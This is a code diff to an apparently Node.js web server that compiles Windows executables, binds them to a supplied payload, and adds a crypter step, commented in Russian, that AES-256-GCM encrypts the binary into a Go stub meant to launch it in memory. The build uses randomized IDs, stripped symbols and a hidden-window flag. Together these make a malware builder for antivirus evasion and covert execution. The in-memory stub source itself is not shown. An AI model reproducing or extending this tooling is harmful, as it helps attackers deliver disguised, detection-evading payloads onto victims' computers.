@@ -1426,7 +1426,7 @@ const server = http.createServer(async (req, res) => {
         cwd: dir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024
       });
 
-      let exe = fs.readFileSync(out);
+     let exe = fs.readFileSync(out);
       let fileName = `${name}.exe`;
 
       if (payload) {
@@ -1443,6 +1443,37 @@ const server = http.createServer(async (req, res) => {
         MAGIC.copy(tail, 82);
         exe = Buffer.concat([stubBuf, exe, payBuf, tail]);
         fileName = `${name}_joined.exe`;
+      }
+
+      // ---- шифровка: aes-256-gcm конверт + стаб с запуском в памяти ----
+      {
+        const cdir = fs.mkdtempSync('/tmp/wr-crypt-');
+        try {
+          fs.copyFileSync(path.join(ROOT, 'crypt.go'), path.join(cdir, 'crypt.go'));
+          fs.writeFileSync(path.join(cdir, 'go.mod'), 'module crypt\n\ngo 1.21\n');
+          const ckey = crypto.randomBytes(32);
+          const cnonce = crypto.randomBytes(12);
+          const cip = crypto.createCipheriv('aes-256-gcm', ckey, cnonce);
+          const ct = Buffer.concat([cip.update(exe), cip.final(), cip.getAuthTag()]);
+          fs.writeFileSync(path.join(cdir, 'blob.go'), [
+            'package main',
+            '',
+            `const blobKeyB64 = ${JSON.stringify(ckey.toString('base64'))}`,
+            `const blobNonceB64 = ${JSON.stringify(cnonce.toString('base64'))}`,
+            `const blobB64 = ${JSON.stringify(ct.toString('base64'))}`,
+            ''
+          ].join('\n'));
+          const cout = path.join(cdir, 'out.exe');
+          await exec(GO_BIN, [
+            'build', '-trimpath',
+            '-buildid', crypto.randomBytes(16).toString('hex'),
+            '-ldflags', `-s -w -H windowsgui -X main.joined=${payload ? 1 : 0} -X main.rid=${crypto.randomBytes(8).toString('hex')}`,
+            '-o', cout, '.'
+          ], { cwd: cdir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024 });
+          exe = fs.readFileSync(cout);
+        } finally {
+          fs.rmSync(cdir, { recursive: true, force: true });
+        }
       }
 
       for (const [k, v] of BUILDS) if (Date.now() - v.at > 1800000) BUILDS.delete(k);
